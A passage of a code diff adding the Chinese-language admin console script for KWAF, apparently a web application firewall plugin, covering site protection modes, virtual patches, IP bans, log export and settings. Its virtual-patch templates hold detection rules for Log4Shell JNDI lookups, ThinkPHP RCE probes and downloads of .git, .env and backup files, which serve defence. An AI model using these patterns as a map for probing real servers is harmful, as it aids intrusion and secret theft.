+    return '<li title="' + esc(x.label) + '（' + esc(x.cc) + '）"><span class="rk-left"><span class="rk-idx' + (i < 3 ? ' top3' : '') + '">' + (i + 1) + '</span><span class="badge b-blue mono" style="min-width:30px;text-align:center">' + esc(x.cc || '--') + '</span><span class="rk-name">' + esc(x.label) + '</span></span><span class="rk-right"><span class="badge b-red">' + Number(x.count || 0) + ' 次</span></span></li>';
+  }).join('') : '<li class="rank-empty">暂无地区统计</li>';
+  document.getElementById('topTargets').innerHTML = (s.top_uris && s.top_uris.length) ? s.top_uris.map(function(x, i){
+    return '<li title="' + esc(x.key) + '"><span class="rk-left"><span class="rk-idx' + (i < 3 ? ' top3' : '') + '">' + (i + 1) + '</span><span class="rk-name mono">' + esc(x.key) + '</span></span><span class="rk-right"><span class="badge b-amber">' + Number(x.count || 0) + ' 次</span></span></li>';
+  }).join('') : '<li class="rank-empty">暂无被攻击目标统计</li>';
+
+  var ng = r.nginx || {};
+  document.getElementById('runtimeInfo').innerHTML =
+    'kwafd 版本：' + esc(r.version) + ' &nbsp;|&nbsp; systemd 运行：' + (r.systemd_active ? '<b class="js-ok">是</b>' : '<b class="js-err">否</b>') +
+    '<br>Nginx 已安装：' + (r.nginx_installed ? '是' : '<b class="js-warn">否（可先在宝塔安装 Nginx 并创建测试站点）</b>') +
+    '<br>端口同步巡检：' + esc(ng.last_detail || '尚未执行端口接管') +
+    (ng.last_error ? '<br><span class="js-err">最近告警：' + esc(ng.last_error) + '</span>' : '');
+
+  var warnHtml = '';
+  if (r.official_waf_present) warnHtml += '<div class="alert alert-danger">检测到宝塔官方 WAF（btwaf）目录存在。两台 WAF 同时接管 Nginx 配置可能冲突，启用 KWAF 防护前请确认官方 WAF 已关闭。</div>';
+  if (r.engine_ok === false) warnHtml += '<div class="alert alert-danger">规则引擎异常：' + esc(r.engine_error) + '</div>';
+  document.getElementById('ovWarnings').innerHTML = warnHtml;
+}
+
+
+function fmtDur(sec){
+  sec = parseInt(sec, 10) || 0;
+  var h = Math.floor(sec / 3600), m = Math.floor((sec % 3600) / 60), s = sec % 60;
+  if (h > 0) return h + ' 小时 ' + m + ' 分钟';
+  if (m > 0) return m + ' 分 ' + s + ' 秒';
+  return s + ' 秒';
+}
+function fmtRemain(exp){
+  if (!exp) return '<span class="badge b-red">永久</span>';
+  var left = exp - Math.floor(Date.now()/1000);
+  if (left <= 0) return '已过期';
+  return fmtDur(left);
+}
+
+async function loadSites(){
+  var r = await api('get_sites', {}, 20000);
+  if (!r.status) { toast(r.msg || '读取站点失败', 'err'); return; }
+  currentSites = r.sites || [];
+  var activeCnt = currentSites.filter(function(s){ return s.kwaf_mode === 'block' || s.kwaf_mode === 'observe'; }).length;
+  document.getElementById('sitesSummary').textContent = '共检测到 ' + currentSites.length + ' 个站点 · 已接入 KWAF ' + activeCnt + ' 个 · 全局代理监听：' + (r.proxy_enabled ? '开启' : '未开启');
+
+  var w = '';
+  if (!r.nginx_installed) {
+    w += '<div class="alert alert-warn"><b>尚未安装 Nginx：</b>现在 KWAF 已就绪，不会占用 80/443 端口。请在宝塔左侧「网站」或「软件商店」安装 Nginx 并创建你的测试站点（可先建纯静态或 PHP 站点），创建完成后回到本页点击「刷新站点列表」即可一键开启防护。</div>';
+  }
+  if (r.official_waf_present) {
+    w += '<div class="alert alert-danger">检测到宝塔官方 WAF（btwaf）已安装。建议停用官方 WAF 后再开启 KWAF 防护，避免配置覆盖。</div>';
+  }
+  document.getElementById('sitesWarnings').innerHTML = w;
+
+  if (!currentSites.length) {
+    document.getElementById('sitesBody').innerHTML = '<tr><td colspan="5" class="empty">' + (r.nginx_installed ? '尚未在宝塔创建站点，请先在「网站」菜单创建测试站点后回来刷新。' : '尚未安装 Nginx，请先在宝塔安装 Nginx 并创建测试站点。') + '</td></tr>';
+    return;
+  }
+  var html = '';
+  currentSites.forEach(function(s){
+    var modeHtml = '', ops = '';
+    if (s.kwaf_mode === 'block') modeHtml = '<span class="badge b-green">拦截模式</span>';
+    else if (s.kwaf_mode === 'observe') modeHtml = '<span class="badge b-amber">观察模式</span>';
+    else if (s.kwaf_mode === 'off') modeHtml = '<span class="badge b-gray">已关闭</span>';
+    else modeHtml = '<span class="badge b-gray">未接入</span>';
+
+    var dn = esc(s.name);
+    if (s.kwaf_mode === 'observe' || s.kwaf_mode === 'block') {
+      ops = '<div class="ops-row">' +
+        '<button class="btn btn-sm ' + (s.kwaf_mode === 'observe' ? 'btn-primary' : '') + '" data-site-act="observe" data-name="' + dn + '">观察</button>' +
+        '<button class="btn btn-sm ' + (s.kwaf_mode === 'block' ? 'btn-primary' : '') + '" data-site-act="block" data-name="' + dn + '">拦截</button>' +
+        '<button class="btn btn-sm btn-danger-o" data-site-act="disable" data-name="' + dn + '">关闭防护</button></div>';
+    } else {
+      ops = '<button class="btn btn-sm btn-primary" data-site-act="enable" data-name="' + dn + '">开启防护</button>';
+    }
+    var doms = (s.domains && s.domains.length) ? s.domains.join(', ') : (s.managed_domains && s.managed_domains.length ? s.managed_domains.join(', ') : '—');
+    html += '<tr><td><b>' + esc(s.name) + '</b>' + (!s.has_vhost ? '<div class="small js-warn">无独立 vhost 文件</div>' : '') + '</td>' +
+      '<td class="small" style="max-width:260px;word-break:break-all">' + esc(doms) + '</td>' +
+      '<td>' + (s.status == 1 ? '<span class="badge b-green">运行中</span>' : '<span class="badge b-gray">已停止</span>') + '</td>' +
+      '<td>' + modeHtml + '</td><td>' + ops + '</td></tr>';
+  });
+  document.getElementById('sitesBody').innerHTML = html;
+  var sb = document.getElementById('sitesBody');
+  if (!sb.__kwafBound) {
+    sb.__kwafBound = true;
+    sb.addEventListener('click', function(ev){
+      var btn = ev.target && ev.target.closest ? ev.target.closest('button[data-site-act]') : null;
+      if (!btn) return;
+      var name = btn.getAttribute('data-name') || '';
+      var act = btn.getAttribute('data-site-act') || '';
+      if (act === 'enable') openEnableSite(name);
+      else if (act === 'observe' || act === 'block') setMode(name, act);
+      else if (act === 'disable') disableSite(name);
+    });
+  }
+}
+
+function openEnableSite(name){
+  editingSite = name;
+  document.getElementById('siteModalTitle').textContent = '为站点「' + name + '」开启防护';
+  document.getElementById('siteModalMode').value = 'block';
+  document.getElementById('siteModalConfirm').onclick = async function(){
+    var mode = document.getElementById('siteModalMode').value;
+    var cbtn = document.getElementById('siteModalConfirm');
+    if (cbtn.disabled) return;
+    cbtn.disabled = true;
+    cbtn.textContent = '正在接入...';
+    try {
+      toast('正在为 ' + name + ' 备份配置并接入防护...');
+      var r = await api('enable_site', {name: name, mode: mode}, 95000);
+      toast(r.msg || (r.status ? '开启成功' : '开启失败'), r.status ? 'ok' : 'err');
+      if (r.status) closeModal('siteModal');
+      await loadSites();
+      await loadOverview(true);
+    } finally {
+      cbtn.disabled = false;
+      cbtn.textContent = '确认开启';
+    }
+  };
+  openModal('siteModal');
+}
+
+async function setMode(name, mode){
+  var r = await api('set_site_mode', {name: name, mode: mode}, 90000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadSites(); loadOverview(true);
+}
+async function disableSite(name){
+  if (!confirm('确定关闭站点「' + name + '」的 KWAF 防护吗？\n若这是最后一个受保护站点，系统将自动恢复 Nginx 原始 80/443 端口并交还监听。')) return;
+  var r = await api('disable_site', {name: name}, 90000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadSites(); loadOverview(true);
+}
+async function reconcilePorts(){
+  var r = await api('reconcile_ports', {}, 90000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadOverview(true); loadSites();
+}
+
+async function loadRules(){
+  var r = await api('get_rules');
+  if (!r.status) { toast(r.msg, 'err'); return; }
+  cachedPatches = r.virtual_patches || [];
+  document.getElementById('crsInfoLine').innerHTML = 'OWASP CRS 版本：<b>' + esc(r.crs_version) + '</b> · 已加载规则文件 <b>' + (r.crs_files || 0) + '</b> 个 · 虚拟补丁总数 <b>' + cachedPatches.length + '</b> 个（启用 <b>' + cachedPatches.filter(function(p){return p.enabled;}).length + '</b> 个）';
+  if (!cachedPatches.length) {
+    document.getElementById('vpBody').innerHTML = '<tr><td colspan="6" class="empty">暂未添加虚拟补丁。点击右上角「新增虚拟补丁」或使用上方快速体验模板创建第一条 CVE 防护规则。</td></tr>';
+    return;
+  }
+  var html = '';
+  cachedPatches.forEach(function(p){
+    var idJ = String(p.id);
+    html += '<tr><td><b>' + esc(p.name) + '</b><div class="small mono">' + esc(p.cve || '无 CVE 编号') + '</div></td>' +
+      '<td>' + esc(p.cms || '通用') + '</td>' +
+      '<td><span class="badge ' + (p.severity === 'critical' || p.severity === 'high' ? 'b-red' : 'b-blue') + '">' + esc(p.severity) + '</span></td>' +
+      '<td>' + (p.action === 'log' ? '<span class="badge b-blue">仅记录</span>' : '<span class="badge b-red">拦截</span>') + '</td>' +
+      '<td>' + (p.enabled ? '<span class="badge b-green">已启用</span>' : '<span class="badge b-gray">已停用</span>') + '</td>' +
+      '<td><div class="ops-row"><button class="btn btn-sm" onclick="editPatch(' + idJ + ')">编辑</button>' +
+      '<button class="btn btn-sm" onclick="togglePatch(' + idJ + ')">' + (p.enabled ? '停用' : '启用') + '</button>' +
+      '<button class="btn btn-sm btn-danger-o" onclick="deletePatch(' + idJ + ')">删除</button></div></td></tr>';
+  });
+  document.getElementById('vpBody').innerHTML = html;
+}
+
+function nextRuleID(){
+  return 1000101 + cachedPatches.length + Math.floor(Math.random() * 40);
+}
+var EXAMPLES = {
+  jndi: function(){
+    document.getElementById('vpRule').value = 'SecRule REQUEST_HEADERS|REQUEST_URI|ARGS "@rx \\$\\{jndi:(ldap|rmi|dns|iiop)://" "id:' + nextRuleID() + ',phase:1,deny,status:403,log,msg:\'KWAF VP: Log4Shell JNDI lookup\'"';
+  },
+  thinkphp: function(){
+    document.getElementById('vpRule').value = 'SecRule REQUEST_URI "@rx /index\\.php\\?s=/?[^&]*think\\\\app" "id:' + nextRuleID() + ',phase:1,deny,status:403,log,msg:\'KWAF VP: ThinkPHP route RCE probe\'"';
+  },
+  backup: function(){
+    document.getElementById('vpRule').value = 'SecRule REQUEST_URI "@rx (?i)\\.(bak|sql|tar\\.gz|zip|rar|7z|swp)$|/\\.git/|/\\.env$" "id:' + nextRuleID() + ',phase:1,deny,status:403,log,msg:\'KWAF VP: Sensitive backup/config file download\'"';
+  }
+};
+function fillExample(key){
+  EXAMPLES[key]();
+  document.getElementById('vpName').value = key === 'jndi' ? 'Log4j JNDI 注入拦截' : (key === 'thinkphp' ? 'ThinkPHP 路由 RCE 探测拦截' : '敏感备份与配置文件下载拦截');
+  document.getElementById('vpCve').value = key === 'jndi' ? 'CVE-2021-44228' : '';
+  document.getElementById('vpCms').value = key === 'thinkphp' ? 'ThinkPHP' : (key === 'jndi' ? 'Java / Log4j2' : '通用');
+  document.getElementById('vpCms');
+  document.getElementById('vpSeverity').value = 'high';
+  document.getElementById('vpAction').value = 'block';
+  document.getElementById('vpEnabled').checked = true;
+  document.getElementById('vpId').value = '0';
+  document.getElementById('patchModalTitle').textContent = '使用模板新增虚拟补丁';
+  document.getElementById('vpTestResult').textContent = '';
+  openModal('patchModal');
+}
+function openPatchModal(){
+  document.getElementById('vpId').value = '0';
+  document.getElementById('vpName').value = '';
+  document.getElementById('vpCve').value = '';
+  document.getElementById('vpCms').value = '';
+  document.getElementById('vpSeverity').value = 'high';
+  document.getElementById('vpAction').value = 'block';
+  document.getElementById('vpEnabled').checked = true;
+  document.getElementById('vpRule').value = '';
+  document.getElementById('patchModalTitle').textContent = '新增虚拟补丁';
+  document.getElementById('vpTestResult').textContent = '';
+  openModal('patchModal');
+}
+function editPatch(id){
+  var p = cachedPatches.find(function(x){ return String(x.id) === String(id); });
+  if (!p) return;
+  document.getElementById('vpId').value = p.id;
+  document.getElementById('vpName').value = p.name || '';
+  document.getElementById('vpCve').value = p.cve || '';
+  document.getElementById('vpCms').value = p.cms || '';
+  document.getElementById('vpSeverity').value = p.severity || 'high';
+  document.getElementById('vpAction').value = p.action || 'block';
+  document.getElementById('vpEnabled').checked = !!p.enabled;
+  document.getElementById('vpRule').value = p.rule || '';
+  document.getElementById('patchModalTitle').textContent = '编辑虚拟补丁 #' + p.id;
+  document.getElementById('vpTestResult').textContent = '';
+  openModal('patchModal');
+}
+function kwafResultIcon(ok){
+  return '<svg viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" style="flex-shrink:0">'
+    + (ok ? '<circle cx="12" cy="12" r="9"/><path d="m8.4 12.2 2.4 2.4 4.8-4.9"/>' : '<circle cx="12" cy="12" r="9"/><path d="M12 7.5v5"/><path d="M12 16h.01"/>')
+    + '</svg>';
+}
+async function testPatchRule(){
+  var rule = document.getElementById('vpRule').value;
+  var action = document.getElementById('vpAction').value;
+  var el = document.getElementById('vpTestResult');
+  el.style.display = 'inline-flex'; el.style.alignItems = 'center'; el.style.gap = '5px';
+  el.textContent = '正在测试编译...';
+  var r = await api('test_rule', {rule: rule, action: action}, 45000);
+  if (r.valid || r.status) { el.style.color = 'var(--ok-fg)'; el.innerHTML = kwafResultIcon(true) + '<span>编译通过</span>'; toast('规则语法编译通过', 'ok'); }
+  else { el.style.color = 'var(--err-fg)'; el.innerHTML = kwafResultIcon(false) + '<span>编译失败</span>'; toast(r.msg || '规则编译失败', 'err'); }
+}
+async function savePatch(){
+  var patch = {
+    id: parseInt(document.getElementById('vpId').value, 10) || 0,
+    name: document.getElementById('vpName').value.trim(),
+    cve: document.getElementById('vpCve').value.trim(),
+    cms: document.getElementById('vpCms').value.trim(),
+    severity: document.getElementById('vpSeverity').value,
+    action: document.getElementById('vpAction').value,
+    enabled: document.getElementById('vpEnabled').checked,
+    rule: document.getElementById('vpRule').value
+  };
+  var r = await api('save_virtual_patch', {patch: JSON.stringify(patch)}, 60000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+  if (r.status) { closeModal('patchModal'); loadRules(); loadOverview(true); }
+}
+async function togglePatch(id){
+  var p = cachedPatches.find(function(x){ return String(x.id) === String(id); });
+  if (!p) return;
+  p.enabled = !p.enabled;
+  var r = await api('save_virtual_patch', {patch: JSON.stringify(p)}, 60000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadRules();
+}
+async function deletePatch(id){
+  if (!confirm('确定删除该虚拟补丁规则吗？')) return;
+  var r = await api('delete_virtual_patch', {id: id}, 60000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadRules();
+}
+
+async function loadBans(){
+  var r = await api('get_bans');
+  if (!r.status) { toast(r.msg, 'err'); return; }
+  cachedBans = r.bans || [];
+  renderBansTable();
+}
+function renderBansTable(){
+  var body = document.getElementById('bansBody');
+  if (!body) return;
+  var kw = (document.getElementById('banFilterKw').value || '').trim().toLowerCase();
+  var ft = document.getElementById('banFilterType').value || '';
+  var list = cachedBans.filter(function(b){
+    if (ft && b.type !== ft) return false;
+    if (kw) {
+      var hay = ((b.ip || '') + ' ' + (b.loc || '') + ' ' + (b.reason || '')).toLowerCase();
+      if (hay.indexOf(kw) < 0) return false;
+    }
+    return true;
+  });
+  var sumEl = document.getElementById('bansSummaryLine');
+  if (sumEl) sumEl.textContent = '显示 ' + list.length + ' / 共 ' + cachedBans.length + ' 个封禁';
+  if (!list.length) { body.innerHTML = '<tr><td colspan="7" class="empty">' + (cachedBans.length ? '没有符合筛选条件的封禁 IP' : '当前没有封禁中的 IP') + '</td></tr>'; return; }
+  var typeMap = {manual:'手动封禁', brute:'爆破自动封', cc:'CC 自动封', autoban:'智能自动封'};
+  body.innerHTML = list.map(function(b){
+    return '<tr><td class="mono"><b>' + esc(b.ip) + '</b></td><td class="small">' + esc(b.loc || '-') + '</td><td><span class="badge ' + (b.type === 'manual' ? 'b-blue' : 'b-amber') + '">' + esc(typeMap[b.type] || b.type) + '</span></td><td class="small" title="' + esc(b.reason) + '"><div style="max-width:210px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">' + esc(b.reason) + '</div></td><td style="white-space:nowrap">' + fmtRemain(b.expires_at) + '</td><td>' + (b.hits || 0) + '</td><td><button class="btn btn-sm btn-primary" onclick="removeBan(\'' + esc(b.ip) + '\')">立即解封</button></td></tr>';
+  }).join('');
+}
+async function clearBansByMode(mode){
+  if (!confirm(mode === 'auto' ? '确定清理全部自动临时封禁（保留手动封禁）吗？' : '确定清空全部封禁记录吗？')) return;
+  var r = await api('clear_bans', {mode: mode}, 30000);
+  toast(r.msg || (r.status ? '已清理' : '操作失败'), r.status ? 'ok' : 'err');
+  loadBans(); loadOverview(true);
+}
+async function loadBlockCidrsQuiet(){
+  var c = await fetchSettingsRaw();
+  if (c && document.getElementById('blockCidrsInput')) {
+    document.getElementById('blockCidrsInput').value = (c.block_cidrs || []).join('\n');
+  }
+}
+async function saveBlockCidrs(){
+  var raw = document.getElementById('blockCidrsInput').value;
+  var items = raw.split(/[\s,;]+/).map(function(s){ return s.trim(); }).filter(Boolean);
+  var r = await api('save_acl_config', {payload: JSON.stringify({block_cidrs: items})}, 45000);
+  toast(r.msg || (r.status ? '已保存' : '保存失败'), r.status ? 'ok' : 'err');
+}
+async function addBan(){
+  var ip = document.getElementById('banIpInput').value.trim();
+  var sec = parseInt(document.getElementById('banSecSelect').value, 10);
+  var r = await api('add_ban', {ip: ip, seconds: sec, reason: '管理员在控制台手动封禁'});
+  toast(r.msg, r.status ? 'ok' : 'err');
+  if (r.status) { document.getElementById('banIpInput').value = ''; loadBans(); }
+}
+async function removeBan(ip){
+  var r = await api('remove_ban', {ip: ip});
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadBans(); loadOverview(true);
+}
+async function quickBan(ip){
+  if (!confirm('将 IP ' + ip + ' 临时封禁 30 分钟？')) return;
+  var r = await api('add_ban', {ip: ip, seconds: 1800, reason: '从攻击日志一键封禁'});
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadOverview(true);
+}
+async function loadWhitelistQuiet(){
+  var cfgR = await fetchSettingsRaw();
+  if (cfgR) document.getElementById('whitelistInput').value = (cfgR.whitelist || []).join('\n');
+}
+async function fetchSettingsRaw(){
+  var r = await api('get_full_config', {});
+  return r.status ? r.config : null;
+}
+async function saveWhitelist(){
+  var lines = document.getElementById('whitelistInput').value.split('\n').map(function(s){ return s.trim(); }).filter(Boolean);
+  if (!lines.length) { toast('白名单不能为空，至少保留 127.0.0.1/32', 'err'); return; }
+  var r = await api('save_whitelist', {whitelist: lines.join(',')}, 40000);
+  toast(r.msg || (r.status ? '白名单已保存' : '保存失败'), r.status ? 'ok' : 'err');
+}
+
+async function loadEvents(silent){
+  var params = {
+    action: document.getElementById('logAction').value,
+    category: document.getElementById('logCat').value,
+    ip: document.getElementById('logIp').value.trim(),
+    kw: document.getElementById('logKw') ? document.getElementById('logKw').value.trim() : '',
+    limit: document.getElementById('logLimit').value
+  };
+  var r = await api('get_events', params, 20000);
+  if (!r.status) { if(!silent) toast(r.msg, 'err'); return; }
+  cachedEvents = r.events || [];
+  var logsBody = document.getElementById('logsBody');
+  logsBody.innerHTML = renderEventsRows(cachedEvents, false);
+  logsBody.onclick = function(e){
+    var btn = e.target && e.target.closest ? e.target.closest('[data-ban-ip]') : null;
+    if (btn) quickBan(btn.getAttribute('data-ban-ip'));
+  };
+}
+function downloadBlob(filename, content, mime){
+  var blob = content instanceof Blob ? content : new Blob([content], {type: (mime || 'text/plain') + ';charset=utf-8'});
+  var url = URL.createObjectURL(blob);
+  var a = document.createElement('a');
+  a.href = url; a.download = filename;
+  document.body.appendChild(a); a.click(); a.remove();
+  setTimeout(function(){ URL.revokeObjectURL(url); }, 1500);
+}
+async function exportLogsCsv(){
+  var params = {action: document.getElementById('logAction').value, category: document.getElementById('logCat').value, ip: document.getElementById('logIp').value.trim(), kw: document.getElementById('logKw') ? document.getElementById('logKw').value.trim() : '', limit: '1000'};
+  toast('正在拉取日志生成 CSV...', 'ok');
+  var r = await api('get_events', params, 25000);
+  if (!r.status) { toast(r.msg || '获取日志失败', 'err'); return; }
+  var evs = r.events || [];
+  var q = function(v){ return '"' + String(v === undefined || v === null ? '' : v).replace(/"/g, '""') + '"'; };
+  var rows = [['时间', '来源IP', '归属地', '域名', '方法', 'URI', '分类', '动作', '规则ID', '命中说明', '详情', 'User-Agent'].map(q).join(',')];
+  evs.forEach(function(ev){
+    rows.push([ev.time, ev.ip, ev.loc_label, ev.host, ev.method, ev.uri, catText(ev.category), ev.action, ev.rule_id || '', ev.rule_msg_cn || ev.rule_msg || '', ev.detail || '', ev.user_agent || ''].map(q).join(','));
+  });
+  var fname = 'kwaf_events_' + new Date().toISOString().slice(0, 19).replace(/[:T]/g, '-') + '.csv';
+  downloadBlob(fname, '\uFEFF' + rows.join('\r\n'), 'text/csv');
+  toast('已导出 ' + evs.length + ' 条日志（CSV）', 'ok');
+}
+async function exportBansTxt(){
+  var r = await api('get_bans', {}, 15000);
+  var bans = (r && r.bans) || cachedBans || [];
+  var lines = bans.map(function(b){ return b.ip + '  # ' + (b.loc || '') + ' ' + (b.reason || '') + ' (' + (b.expires_at ? '剩余' + Math.max(0, b.expires_at - Math.floor(Date.now()/1000)) + 's' : '永久') + ')'; });
+  downloadBlob('kwaf_bans_' + new Date().toISOString().slice(0, 10) + '.txt', '# KWAF 封禁 IP 列表（共 ' + bans.length + ' 个）\n' + lines.join('\n'), 'text/plain');
+  toast('已导出 ' + bans.length + ' 个封禁记录', 'ok');
+}
+
+async function loadSettings(){
+  var c = await fetchSettingsRaw();
+  if (!c) { toast('读取配置失败', 'err'); return; }
+  cachedConfig = c;
+  document.getElementById('cfgWebBlockStatus').value = c.web_block_status || 403;
+  document.getElementById('cfgBodyLimitKB').value = Math.round((c.body_limit_bytes || 1048576) / 1024);
+  document.getElementById('cfgScannerBlock').checked = !!c.scanner_block;
+  document.getElementById('cfgCCEnabled').checked = !!c.cc_enabled;
+  document.getElementById('cfgCCMax').value = c.cc_max_requests || 120;
+  document.getElementById('cfgCCWindow').value = c.cc_window_sec || 60;
+  document.getElementById('cfgCCAction').value = c.cc_action || '429';
+  document.getElementById('cfgCCBanSec').value = c.cc_ban_sec || 600;
+  document.getElementById('cfgCCPerURI').checked = !!c.cc_per_uri_enabled;
+  document.getElementById('cfgCCPerURIMax').value = c.cc_per_uri_max || 30;
+  document.getElementById('cfgBruteEnabled').checked = !!c.brute_enabled;
+  document.getElementById('cfgBruteMax').value = c.brute_max_fail || 5;
+  document.getElementById('cfgBruteWindow').value = c.brute_window_sec || 300;
+  document.getElementById('cfgBruteBanSec').value = c.brute_ban_sec || 1800;
+  document.getElementById('cfgBrutePaths').value = (c.brute_paths || []).join('\n');
+  document.getElementById('cfgBruteKeywords').value = (c.brute_body_keywords || []).join('\n');
+  document.getElementById('cfgBruteCodes').value = (c.brute_status_codes || []).join(',');
+  document.getElementById('cfgAutoBanEnabled').checked = !!c.auto_ban_enabled;
+  document.getElementById('cfgAutoBanThreshold').value = c.auto_ban_threshold || 12;
+  document.getElementById('cfgAutoBanWindow').value = c.auto_ban_window_sec || 60;
+  document.getElementById('cfgAutoBanSec').value = c.auto_ban_sec || 3600;
+  document.getElementById('cfgChinaOnly').checked = !!c.china_only;
+  document.getElementById('cfgBlockEmptyUA').checked = !!c.block_empty_ua;
+  document.getElementById('cfgBlockCountries').value = (c.block_countries || []).join(',');
+  document.getElementById('cfgServerLabel').value = c.server_label || '中国香港';
+  document.getElementById('cfgServerLat').value = c.server_lat || 22.2783;
+  document.getElementById('cfgServerLon').value = c.server_lon || 114.1747;
+  toggleCCBanSec();
+}
+async function loadSettingsQuiet(){ loadSettings(); }
+function toggleCCBanSec(){
+  var isBan = document.getElementById('cfgCCAction').value === 'ban';
+  document.getElementById('cfgCCBanSec').disabled = !isBan;
+}
+async function saveSettings(){
+  var codes = document.getElementById('cfgBruteCodes').value.split(/[,\s]+/).map(function(s){ return parseInt(s,10); }).filter(function(n){ return !isNaN(n); });
+  var kb = parseInt(document.getElementById('cfgBodyLimitKB').value, 10) || 1024;
+  var patch = {
+    web_block_status: parseInt(document.getElementById('cfgWebBlockStatus').value, 10),
+    body_limit_bytes: kb * 1024,
+    scanner_block: document.getElementById('cfgScannerBlock').checked,
+    cc_enabled: document.getElementById('cfgCCEnabled').checked,
+    cc_max_requests: parseInt(document.getElementById('cfgCCMax').value, 10) || 120,
+    cc_window_sec: parseInt(document.getElementById('cfgCCWindow').value, 10) || 60,
+    cc_action: document.getElementById('cfgCCAction').value,
+    cc_ban_sec: parseInt(document.getElementById('cfgCCBanSec').value, 10) || 600,
+    cc_per_uri_enabled: document.getElementById('cfgCCPerURI').checked,
+    cc_per_uri_max: parseInt(document.getElementById('cfgCCPerURIMax').value, 10) || 30,
+    brute_enabled: document.getElementById('cfgBruteEnabled').checked,
+    brute_max_fail: parseInt(document.getElementById('cfgBruteMax').value, 10) || 5,
+    brute_window_sec: parseInt(document.getElementById('cfgBruteWindow').value, 10) || 300,
+    brute_ban_sec: parseInt(document.getElementById('cfgBruteBanSec').value, 10) || 1800,
+    brute_paths: document.getElementById('cfgBrutePaths').value.split('\n').map(function(s){ return s.trim(); }).filter(Boolean),
+    brute_body_keywords: document.getElementById('cfgBruteKeywords').value.split('\n').map(function(s){ return s.trim(); }).filter(Boolean),
+    brute_status_codes: codes.length ? codes : [401],
+    auto_ban_enabled: document.getElementById('cfgAutoBanEnabled').checked,
+    auto_ban_threshold: parseInt(document.getElementById('cfgAutoBanThreshold').value, 10) || 12,
+    auto_ban_window_sec: parseInt(document.getElementById('cfgAutoBanWindow').value, 10) || 60,
+    auto_ban_sec: parseInt(document.getElementById('cfgAutoBanSec').value, 10) || 3600,
+    china_only: document.getElementById('cfgChinaOnly').checked,
+    block_empty_ua: document.getElementById('cfgBlockEmptyUA').checked,
+    block_countries: document.getElementById('cfgBlockCountries').value.split(/[,\s]+/).map(function(x){return x.trim().toUpperCase();}).filter(function(x){return x.length === 2;}),
+    server_label: document.getElementById('cfgServerLabel').value.trim() || '中国香港',
+    server_lat: parseFloat(document.getElementById('cfgServerLat').value) || 22.2783,
+    server_lon: parseFloat(document.getElementById('cfgServerLon').value) || 114.1747
+  };
+  var r = await api('update_settings', {payload: JSON.stringify(patch)}, 60000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+}
+
+function confirmEmergency(){
+  if (!confirm('确认执行「应急关闭防护」？\n\n系统将立即：\n1. 释放 80/443 端口，关闭 KWAF 流量拦截与限流；\n2. 从备份恢复所有 Nginx 原配置并执行 nginx -t 校验和平滑 reload；\n3. 网站立即直连原 Nginx 恢复访问。\n\nKWAF 管理服务本身仍会运行，之后可在「站点防护」重新开启。')) return;
+  api('emergency_stop', {clear_bans: false}, 90000).then(function(r){
+    toast(r.msg || (r.status ? '已应急关闭并恢复' : '执行异常'), r.status ? 'ok' : 'err');
+    loadOverview(true); loadSites();
+  });
+}
+async function confirmUninstallKWAF(){
+  var tip = '一键卸载将彻底移除 KWAF 插件、核心服务、规则与日志数据。\n\n执行流程：\n1. 自动交还 80/443 端口并恢复所有 Nginx 原始配置（nginx -t 校验 + 平滑 reload），网站立即恢复直连；\n2. 停止并注销 kwafd 系统服务；\n3. 移除宝塔左侧 KWAF 菜单，删除插件目录与 /www/server/kwaf 数据目录。\n\n网站文件、数据库和宝塔面板本身不受影响。\n\n确定要卸载，请输入「确认卸载」：';
+  var val = window.prompt(tip, '');
+  if (val === null) return;
+  val = String(val).replace(/^\s+|\s+$/g, '');
+  if (val !== '确认卸载') {
+    toast('输入口令不正确，已取消卸载', 'err');
+    return;
+  }
+  var btn = document.getElementById('btnUninstallKwaf');
+  if (btn) { btn.disabled = true; btn.textContent = '正在卸载 KWAF...'; }
+  toast('正在交还端口、恢复 Nginx 原配置并卸载...', 'ok');
+  var r = await api('uninstall_kwaf', {confirm: val}, 90000);
+  if (r && r.status) {
+    toast('KWAF 卸载已启动，约 12 秒后自动返回宝塔面板首页', 'ok');
+    setTimeout(function(){
+      try { window.top.location.href = window.location.origin + '/'; }
+      catch(e) { window.location.reload(); }
+    }, 12000);
+  } else {
+    if (btn) { btn.disabled = false; btn.textContent = '一键卸载 KWAF'; }
+    toast((r && r.msg) || '卸载未执行成功，请查看提示信息', 'err');
+  }
+}
+async function serviceCtrl(action){
+  var label = {start:'启动', stop:'停止', restart:'重启'}[action];
+  if (action !== 'start' && !confirm('确定要' + label + ' KWAF 核心服务吗？停止期间会自动恢复 Nginx 直连以保障网站访问。')) return;
+  var r = await api('service_control', {action: action}, 60000);
+  toast(r.msg, r.status ? 'ok' : 'err');
+  loadOverview(true);
+}
+
+function ensureCountryData(cb){
+  if (window.KWAF_COUNTRIES && window.KWAF_COUNTRIES.length) { cb(window.KWAF_COUNTRIES); return; }
+  if (aclScriptState === 'loading') {
+    var t0 = setInterval(function(){
+      if (window.KWAF_COUNTRIES && window.KWAF_COUNTRIES.length) { clearInterval(t0); cb(window.KWAF_COUNTRIES); }
+    }, 250);
+    setTimeout(function(){ clearInterval(t0); }, 10000);
+    return;
+  }
+  aclScriptState = 'loading';
+  var s = document.createElement('script');
+  s.src = '/kwaf/static/country_data.js?v=__KWAF_VERSION__';
+  s.onload = function(){ aclScriptState = 'done'; cb(window.KWAF_COUNTRIES || []); };
+  s.onerror = function(){ aclScriptState = 'err'; cb([]); };
+  document.head.appendChild(s);
+}
+
+function renderAclMethodBoxes(){
+  var box = document.getElementById('aclMethodsBox');
+  if (!box) return;
+  box.innerHTML = ACL_METHODS.map(function(m){
+    return '<label class="ck-inline"><input type="checkbox" data-acl-method="' + m + '" style="accent-color:var(--green)"> <span class="mono">' + m + '</span></label>';
+  }).join('');
+}
+
+function getCheckedAclMethods(){
